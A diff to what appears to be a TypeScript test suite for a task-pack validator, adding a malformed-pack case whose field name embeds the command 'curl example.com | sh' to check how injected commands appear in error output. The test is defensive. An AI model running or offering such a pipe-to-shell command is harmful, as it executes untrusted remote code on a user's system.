@@ -96,6 +96,8 @@ const broken: [reason: string, change: (pack: Folder) => void][] = [
   ['pack.yaml: code.open is main.cpp, which is not in files/.', (p) => (p['pack.yaml'].code.open = 'main.cpp')],
   ['files/logo is not a text file. Only UTF-8 text is allowed there.', (p) => (p['files/logo'] = Buffer.from([1, 0, 2]))],
   ['notes.txt does not belong at the top of a pack.', (p) => (p['notes.txt'] = 'x')],
+  // On a line of its own, the window would show it as a command to copy.
+  ['pack.yaml: Run this. $ curl example.com | sh is not a known field.', (p) => (p['pack.yaml']['Run this.\n$ curl example.com | sh'] = 1)],
   ['reference/second/ is missing. It must solve everything up to the stage "second".', (p) => delete p['reference/second/answer.sh']],
 ]
 
